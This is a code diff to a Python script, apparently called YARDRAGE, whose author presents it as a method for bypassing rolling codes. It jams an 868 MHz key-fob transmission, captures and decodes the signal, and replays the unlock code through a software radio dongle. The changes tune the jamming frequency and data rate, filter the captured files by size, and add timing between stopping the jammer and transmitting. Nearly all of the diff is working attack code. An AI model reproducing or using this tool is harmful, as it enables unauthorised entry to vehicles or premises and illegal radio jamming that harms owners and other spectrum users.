@@ -1,9 +1,10 @@
 #!/usr/bin/python
-#########################################
-#   Author: Gon Nespral (@gonespral)    #
-#   MY OWN METHOD FOR BYPASSING ROLL    #
-#   ING CODES. SAMY IS MY HERO          #
-#########################################
+##########################################
+#   ----------Y A R D R A G E----------  #
+#   Author: Gon Nespral (@gonespral)     #
+#   MY OWN METHOD FOR BYPASSING ROLL     #
+#   ING CODES. SAMY IS MY HERO           #
+##########################################
 
 import numpy
 import scipy.signal
@@ -14,12 +15,15 @@ import time
 
 #CONFIG
 freq = 868.4e6 #Hz
+jam_freq = 868.2e6 #Hz
 baud_rate = 10700 #Symbols/second
+jam_baud_rate = 2400
 packet_length = 159 #Bits
 repeat = 10
 max_samples = 1000000
 debug = True
-super_debug = True #Lots of ugly output
+super_debug = False #Lots of ugly output
+file_size_tresh = 135e3
 preamble = "010101010101010101011111111100000"
 preamble2 = "11111111100000"
 unlock_command = "10110"
@@ -35,7 +39,7 @@ RED = "\033[1;31m"
 GREEN = "\033[0;32m"
 RESET = "\033[0;0m"
 
-os.system("rm file*")
+#os.system("rm file*")
 
 def print_config():
     print "[?] Freq: " + str(freq) + "Hz"
@@ -135,9 +139,9 @@ def organise_hex(final_data):
 
 def jam():
     d.setMdmModulation(MOD_ASK_OOK)
-    d.setFreq(int(freq) - 250000)
+    d.setFreq(jam_freq)
     d.makePktFLEN(0)
-    d.setMdmDRate(1000)
+    d.setMdmDRate(jam_baud_rate)
     d.setModeTX()
     print GREEN + "[!] JAMMIN'" + RESET
 
@@ -149,7 +153,7 @@ def filter_data():
     while True:
         dir = os.listdir(directory)
         for i in dir:
-            if '.dat' in i:
+            if '.dat' in i and os.path.getsize(str(i)) >= file_size_tresh:
                 if super_debug:
                     print "[!] Testing: " + str(i)
                 data = test(i)
@@ -235,6 +239,7 @@ def start():
         raw_input("[~] Enter to TX")
         if first_iter == True:
             stop_jam()
+            time.sleep(0.5)
         for i in range(repeat/4):
             exec ("d.RFxmit(\"" + hex + "\")")
         first_iter = False
@@ -247,7 +252,3 @@ if __name__ in '__main__':
         d.setModeIDLE()
         os.system('rm file*')
         exit()
-
-#TODO:
-#Test new ANT700 Antenna, FIGURE OUT 1/4 WAVELENGTH OF FREQ (868400000)
-#Change drate of jammer to change signal shape (minimal interference with the RTL-SDR for receiving the signal / lower drate, thinner (less bwidth), better reception for RTL-SDR)
